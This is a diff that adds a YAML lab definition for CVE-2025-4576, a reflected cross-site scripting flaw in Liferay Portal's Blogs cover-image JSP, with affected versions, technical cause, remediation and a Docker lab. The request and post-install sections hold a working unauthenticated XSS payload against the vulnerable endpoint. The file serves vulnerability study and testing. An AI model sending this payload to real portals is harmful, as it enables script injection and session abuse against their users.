@@ -1,0 +1,103 @@
+id: vt-2025-4576
+
+info:
+  name: "Liferay Portal - Reflected XSS in Blogs Cover Image Caption"
+  author: omarkurt
+  description: |
+    Liferay Portal 7.4.0 through 7.4.3.133 and many Liferay DXP releases contain a
+    reflected cross-site scripting flaw in the Blogs module. The JSP
+    entry_cover_image_caption.jsp writes the coverImageURL request parameter into a
+    style attribute without escaping, and the JSP answers a direct request with no
+    login and no blog entry. An attacker sends a victim a link that runs JavaScript in
+    the context of the portal. CISA added the flaw to its Known Exploited
+    Vulnerabilities catalog on 2026-12-16. This lab runs Portal 7.4.3.132 GA132, the
+    last Portal release, which ships the vulnerable blogs-web 6.0.136.
+  type: CVE
+  targets:
+    - liferay-portal
+    - java
+  cve: CVE-2025-4576
+  cvss:
+    score: 6.1
+    severity: medium
+    metrics: "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+  cvss_v4:
+    score: 6.9
+    severity: medium
+    metrics: "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:L/VI:N/VA:N/SC:L/SI:N/SA:N"
+  affected_versions:
+    - "Liferay Portal >= 7.4.0, <= 7.4.3.133"
+    - "Liferay DXP 7.4 GA through update 92"
+    - "Liferay DXP >= 2024.Q1.1, <= 2024.Q1.15"
+    - "Liferay DXP >= 2024.Q2.0, <= 2024.Q2.13"
+    - "Liferay DXP >= 2024.Q3.1, <= 2024.Q3.13"
+    - "Liferay DXP >= 2024.Q4.0, <= 2024.Q4.7"
+    - "Liferay DXP >= 2025.Q1.0, <= 2025.Q1.4"
+  fixed_version: "blogs-web 6.0.139 (DXP 2024.Q1.16, 2025.Q1.5, 2025.Q2.0)"
+  tags:
+    - xss
+    - reflected-xss
+    - unauthenticated
+    - liferay
+    - java
+    - kev
+    - cve-2025
+  references:
+    - https://vulnerabletarget.com/VT-2025-4576
+    - https://nvd.nist.gov/vuln/detail/CVE-2025-4576
+    - https://liferay.dev/portal/security/known-vulnerabilities/-/asset_publisher/jekt/content/CVE-2025-4576
+    - https://github.com/advisories/GHSA-6qcg-28jh-hm7r
+    - https://www.cisa.gov/known-exploited-vulnerabilities-catalog
+
+vulnerabilities:
+  - id: cover_image_url_xss
+    name: "Reflected XSS via coverImageURL in entry_cover_image_caption.jsp"
+    cwe: CWE-79
+    description: |
+      The JSP reads coverImageURL with ParamUtil.getString and prints it inside
+      style="background-image: url(...)" with no escaping. A value that starts with ">
+      closes the attribute and the tag, so the rest of the value becomes markup. The
+      JSP is reachable without a session under /o/blogs-web/.
+    endpoint: /o/blogs-web/blogs/entry_cover_image_caption.jsp
+    method: GET
+    param: coverImageURL
+    location: query
+    auth_required: false
+    request: |
+      GET /o/blogs-web/blogs/entry_cover_image_caption.jsp?coverImageURL=%22%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E HTTP/1.1
+      Host: {{Hostname}}
+    response: |
+      HTTP/1.1 200
+      Content-Type: text/html;charset=ISO-8859-1
+
+      <div  class="aspect-ratio aspect-ratio-8-to-3 aspect-ratio-bg-cover cover-image" style="background-image: url("><script>alert(document.domain)</script>);"></div>
+
+technical: |
+  In blogs-web 6.0.136, line 21 of META-INF/resources/blogs/entry_cover_image_caption.jsp
+  prints <%= coverImageURL %> directly into the style attribute of the cover image div.
+  The caption beside it is escaped with HtmlUtil.escapeAttribute, the URL is not. The
+  fix in blogs-web 6.0.139 escapes the URL before it is written. Because the JSP is
+  served by the OSGi web bundle under /o/blogs-web/, an attacker does not need the
+  Blogs portlet on any page.
+
+impact: |
+  An attacker who gets a user to open a crafted link runs JavaScript in the portal's
+  origin. The script can read page content, act as the user, and target administrators.
+  CISA lists the flaw as exploited in the wild.
+
+remediation:
+  - "Upgrade to a release with blogs-web 6.0.139 or later (DXP 2024.Q1.16, 2025.Q1.5, 2025.Q2.0)"
+  - "If Blogs is not used, stop the com.liferay.blogs.web bundle and confirm the JSP returns 404"
+  - "Block requests to /o/blogs-web/blogs/entry_cover_image_caption.jsp at the proxy until the upgrade"
+
+poc:
+  nuclei:
+    - "vt-2025-4576.nuclei.yaml"
+
+providers:
+  docker-compose:
+    path: "docker-compose.yaml"
+
+post-install:
+  - "Open http://localhost:8080 (first start takes about a minute)"
+  - "Send: /o/blogs-web/blogs/entry_cover_image_caption.jsp?coverImageURL=%22%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E"
